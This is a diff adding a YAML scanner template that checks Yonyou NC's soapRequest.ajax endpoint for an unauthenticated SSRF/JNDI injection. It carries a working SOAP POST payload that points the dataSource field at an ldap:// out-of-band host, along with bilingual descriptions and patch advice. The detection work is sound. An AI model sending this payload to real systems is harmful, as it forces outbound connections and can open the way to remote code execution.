@@ -1,0 +1,58 @@
+Checked: false
+Id: 0
+VulnIde: vuln-conv2-ys-yonyou-soaprequest-ssrf
+CVEId: ''
+PrivilegeVuln: 0
+ScanCategory: web
+DetectMethod: real-poc
+Enabled: true
+Level: high
+RequestConfigs:
+  - Method: POST
+    Url: /uapws/soapRequest.ajax
+    Headers: "Content-Type: application/x-www-form-urlencoded\nX-Requested-With: XMLHttpRequest"
+    PostData: "ws=nc.itf.msgcenter.IMsgCenterWebService&soap=<?xml version=\"1.0\" encoding=\"UTF-8\"?><env:Envelop xmlns:env=\"http://schemas.xmlsoap.org/soap/envelope/\" xmlns:sn=\"http://msgcenter.itf.nc/IMsgCenterWebService\">\r\n<env:Header/>\r\n<env:Body>\r\n<sn:uploadAttachment>\r\n<dataSource>ldap://$oobDomain/Test</dataSource>\r\n<msgtype>?</msgtype>\r\n<pk_sourcemsg>?</pk_sourcemsg>\r\n<filename>?</filename>\r\n<file>?</file>\r\n</sn:uploadAttachment>\r\n</env:Body>\r\n</env:Envelop>"
+    AdditionalParams: ''
+    Remark: 'uploadAttachment 的 dataSource 未过滤，注入 ldap:// 指向反连域名触发 JNDI 外连'
+    ExecuteCondition: ''
+MatchRules:
+  - MatchType: oob
+    ResponseIndex: 0
+    Target: body
+    Condition: contains
+    Content: ''
+    Logic: 'and'
+    OobWaitMs: 8000
+    SpecialRules: []
+TestDepth: single-domain
+Verification: unverified
+Confidence: 70
+Author: TestSecScan
+CweId: 'CWE-918'
+CvssScore: '9.1'
+Fingerprint: ''
+Lang: [java]
+Tags: [ssrf, oob]
+TagStatus: auto
+TagSource: auto
+CvssVector: ''
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: 用友 NC uapws soapRequest SSRF/JNDI 外连（反连 OOB 判定）
+    Description: |
+      用友 NC /uapws/soapRequest.ajax 的 soap 参数内 uploadAttachment 节点 dataSource 未过滤即参与 JNDI 解析，未认证攻击者可注入 ldap:// 地址使服务端发起外连（可进一步指向恶意 LDAP 服务尝试反序列化利用）。
+      判定依据（反连 OOB）：dataSource 指向 $oobDomain，目标发起 DNS/连接即留痕；未配置反连平台时本模板判否（属漏报）。
+      已知边界：仅验证外连发生，不代表已取得 RCE；出网受控或已修补 JNDI 解析的版本不命中。
+    Solution: |
+      升级用友官方补丁；对 dataSource 做协议与主机白名单校验；出网侧限制对非常规 LDAP 目标的访问。
+    AffectedProducts: 用友 NC / NC Cloud
+  en:
+    Name: Yonyou NC uapws soapRequest SSRF/JNDI Outbound (OOB detection)
+    Description: |
+      The dataSource of the uploadAttachment node inside the soap parameter of /uapws/soapRequest.ajax flows into JNDI unfiltered; unauthenticated attackers inject ldap:// targets to force outbound connections (potentially chaining to a malicious LDAP service).
+      Detection (OOB): dataSource points at $oobDomain; any DNS/connection callback is evidence. Without the reverse platform the template judges negative.
+      Limits: proves outbound connection only, not RCE; egress-controlled or patched builds do not match.
+    Solution: |
+      Apply Yonyou patch; whitelist dataSource protocol/host; restrict outbound LDAP at egress.
+    AffectedProducts: Yonyou NC / NC Cloud
